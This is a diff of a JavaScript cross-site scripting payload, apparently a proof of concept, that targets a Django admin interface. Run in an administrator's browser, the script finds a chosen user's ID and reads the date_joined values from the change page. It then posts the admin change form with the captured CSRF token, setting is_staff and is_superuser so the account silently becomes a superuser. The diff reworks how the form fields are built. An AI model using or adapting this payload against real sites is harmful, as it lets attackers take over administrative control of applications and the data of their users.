@@ -20,33 +20,37 @@
     })
   });
 
-  // ── Step 2: Find user ID from the admin list ──
-  const listHtml = await (await fetch('/admin/accounts/customuser/?q=' + USERNAME)).text();
-  const idMatch = listHtml.match(/\/admin\/accounts\/customuser\/(\d+)\/change\//);
-  if (!idMatch) return;
-  const uid = idMatch[1];
+  // ── Step 2: Find user ID from admin list ──
+  const list = await (await fetch('/admin/accounts/customuser/?q=' + USERNAME)).text();
+  const m = list.match(/\/admin\/accounts\/customuser\/(\d+)\/change\//);
+  if (!m) return;
+  const uid = m[1];
   const changeUrl = '/admin/accounts/customuser/' + uid + '/change/';
 
-  // ── Step 3: Load change form, use FormData to capture everything ──
+  // ── Step 3: Read date_joined from change page ──
   const html = await (await fetch(changeUrl)).text();
-  const doc  = new DOMParser().parseFromString(html, 'text/html');
-  const form = doc.getElementById('customuser_form')
-            || doc.querySelector('#content-main form');
-  if (!form) return;
+  const dj0 = (html.match(/name="date_joined_0"[^>]*value="([^"]*)"/) || [])[1] || '';
+  const dj1 = (html.match(/name="date_joined_1"[^>]*value="([^"]*)"/) || [])[1] || '';
 
-  const fd   = new FormData(form);
+  // ── Step 4: Elevate — explicit fields matching Django admin form ──
   const body = new URLSearchParams();
-  for (const [k, v] of fd.entries()) body.append(k, v);
-
-  // ── Step 4: Force elevation ──
-  body.set('is_active',    'on');
-  body.set('is_staff',     'on');
-  body.set('is_superuser', 'on');
   body.set('csrfmiddlewaretoken', csrf);
+  body.set('username', USERNAME);
+  body.set('first_name', 'XSS');
+  body.set('last_name', 'PoC');
+  body.set('email', EMAIL);
+  body.set('organization', '');
+  body.set('asana_id', '');
+  body.set('is_active', 'on');
+  body.set('is_staff', 'on');
+  body.set('is_superuser', 'on');
+  body.set('last_login_0', '');
+  body.set('last_login_1', '');
+  body.set('date_joined_0', dj0);
+  body.set('date_joined_1', dj1);
+  body.set('initial-date_joined_0', dj0);
+  body.set('initial-date_joined_1', dj1);
   body.set('_save', '');
-  body.delete('_continue');
-  body.delete('_addanother');
 
-  // ── Step 5: Submit → superuser ──
   await fetch(changeUrl, { method: 'POST', body: body });
 })();
